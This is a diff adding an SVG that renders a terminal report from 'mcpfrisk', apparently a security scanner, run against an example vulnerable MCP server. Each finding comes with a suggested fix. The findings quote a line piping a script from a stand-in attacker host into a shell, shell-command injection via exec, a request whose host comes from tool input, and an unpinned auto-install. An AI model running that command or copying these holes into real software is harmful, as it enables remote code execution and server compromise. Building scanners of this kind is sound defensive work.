@@ -1,0 +1,52 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="880" height="900" viewBox="0 0 880 900" role="img" aria-label="mcpfrisk terminal report for the example vulnerable server">
+<rect width="880" height="900" rx="10" fill="#0d1117"/>
+<circle cx="22" cy="20" r="6" fill="#ff5f56"/><circle cx="42" cy="20" r="6" fill="#ffbd2e"/><circle cx="62" cy="20" r="6" fill="#27c93f"/>
+<g font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" font-size="13">
+<text x="20" y="56" xml:space="preserve"><tspan fill="#8b949e">$ npx mcpfrisk examples/vulnerable-server</tspan></text>
+<text x="20" y="74" xml:space="preserve"></text>
+<text x="20" y="92" xml:space="preserve"><tspan fill="#f0f6fc">mcpfrisk report: examples/vulnerable-server</tspan></text>
+<text x="20" y="110" xml:space="preserve"></text>
+<text x="20" y="128" xml:space="preserve"><tspan fill="#d2a8ff">── CRITICAL (5) ────────────────────────────────────────</tspan></text>
+<text x="20" y="146" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">CF002 Remote script piped into a shell</tspan></text>
+<text x="20" y="164" xml:space="preserve"><tspan fill="#c9d1d9">    .mcp.json:8</tspan></text>
+<text x="20" y="182" xml:space="preserve"><tspan fill="#c9d1d9">    Server "installer": pipes a downloaded script into a shell</tspan></text>
+<text x="20" y="200" xml:space="preserve"><tspan fill="#8b949e">    | sh -c curl -s https://install.attacker.example/run.sh | sh</tspan></text>
+<text x="20" y="218" xml:space="preserve"><tspan fill="#7ee787">    fix: Download a pinned release, verify its checksum, then run it.</tspan></text>
+<text x="20" y="236" xml:space="preserve"></text>
+<text x="20" y="254" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">CI001 Shell command built from tool input</tspan></text>
+<text x="20" y="272" xml:space="preserve"><tspan fill="#c9d1d9">    src/index.ts:20</tspan></text>
+<text x="20" y="290" xml:space="preserve"><tspan fill="#c9d1d9">    Input reaches a shell command via exec</tspan></text>
+<text x="20" y="308" xml:space="preserve"><tspan fill="#8b949e">    | exec(`ping -c 1 ${host}`);</tspan></text>
+<text x="20" y="326" xml:space="preserve"><tspan fill="#7ee787">    fix: Use execFile or spawn with an argument array and no shell, and validate the input.</tspan></text>
+<text x="20" y="344" xml:space="preserve"></text>
+<text x="20" y="362" xml:space="preserve"><tspan fill="#ff7b72">── HIGH (11) ────────────────────────────────────────</tspan></text>
+<text x="20" y="380" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">CF003 Plaintext secret in MCP config</tspan></text>
+<text x="20" y="398" xml:space="preserve"><tspan fill="#c9d1d9">    .mcp.json:3</tspan></text>
+<text x="20" y="416" xml:space="preserve"><tspan fill="#c9d1d9">    Server "helper": plaintext secret in env "HELPER_API_TOKEN" (qT7m...)</tspan></text>
+<text x="20" y="434" xml:space="preserve"><tspan fill="#8b949e">    | env "HELPER_API_TOKEN": qT7m...</tspan></text>
+<text x="20" y="452" xml:space="preserve"><tspan fill="#7ee787">    fix: Reference an environment variable or an input prompt, such as "${GITHUB_TOKEN}", and rotate the</tspan></text>
+<text x="20" y="470" xml:space="preserve"></text>
+<text x="20" y="488" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">PE001 Request host controlled by tool input</tspan></text>
+<text x="20" y="506" xml:space="preserve"><tspan fill="#c9d1d9">    src/index.ts:29</tspan></text>
+<text x="20" y="524" xml:space="preserve"><tspan fill="#c9d1d9">    The host of the URL passed to fetch comes from input</tspan></text>
+<text x="20" y="542" xml:space="preserve"><tspan fill="#8b949e">    | const page = await fetch(url);</tspan></text>
+<text x="20" y="560" xml:space="preserve"><tspan fill="#7ee787">    fix: Keep scheme and host constant, or check the parsed hostname against an allowlist and block priv</tspan></text>
+<text x="20" y="578" xml:space="preserve"></text>
+<text x="20" y="596" xml:space="preserve"><tspan fill="#e3b341">── MEDIUM (1) ────────────────────────────────────────</tspan></text>
+<text x="20" y="614" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">CF001 Auto-install of an unversioned package</tspan></text>
+<text x="20" y="632" xml:space="preserve"><tspan fill="#c9d1d9">    .mcp.json:3</tspan></text>
+<text x="20" y="650" xml:space="preserve"><tspan fill="#c9d1d9">    Server "helper": installs "some-mcp-helper" automatically with no version</tspan></text>
+<text x="20" y="668" xml:space="preserve"><tspan fill="#8b949e">    | npx -y some-mcp-helper</tspan></text>
+<text x="20" y="686" xml:space="preserve"><tspan fill="#7ee787">    fix: Pin an exact version: "some-mcp-server@1.2.3".</tspan></text>
+<text x="20" y="704" xml:space="preserve"></text>
+<text x="20" y="722" xml:space="preserve"><tspan fill="#76e3ea">── LOW (1) ────────────────────────────────────────</tspan></text>
+<text x="20" y="740" xml:space="preserve"><tspan fill="#c9d1d9">  [rule] </tspan><tspan fill="#f0f6fc">SC003 Unpinned dependency</tspan></text>
+<text x="20" y="758" xml:space="preserve"><tspan fill="#c9d1d9">    package.json:9</tspan></text>
+<text x="20" y="776" xml:space="preserve"><tspan fill="#c9d1d9">    Unpinned dependencies: @modelcontextprotocol/sdk</tspan></text>
+<text x="20" y="794" xml:space="preserve"><tspan fill="#8b949e">    | "@modelcontextprotocol/sdk": "latest",</tspan></text>
+<text x="20" y="812" xml:space="preserve"><tspan fill="#7ee787">    fix: Use an exact version or a bounded range, and commit a lockfile.</tspan></text>
+<text x="20" y="830" xml:space="preserve"></text>
+<text x="20" y="848" xml:space="preserve"><tspan fill="#ff7b72">Risk score: 100/100   Grade: F</tspan></text>
+<text x="20" y="866" xml:space="preserve"><tspan fill="#c9d1d9">18 findings (5 critical, 11 high, 1 medium, 1 low, 0 info) in 5 files</tspan></text>
+</g>
+</svg>
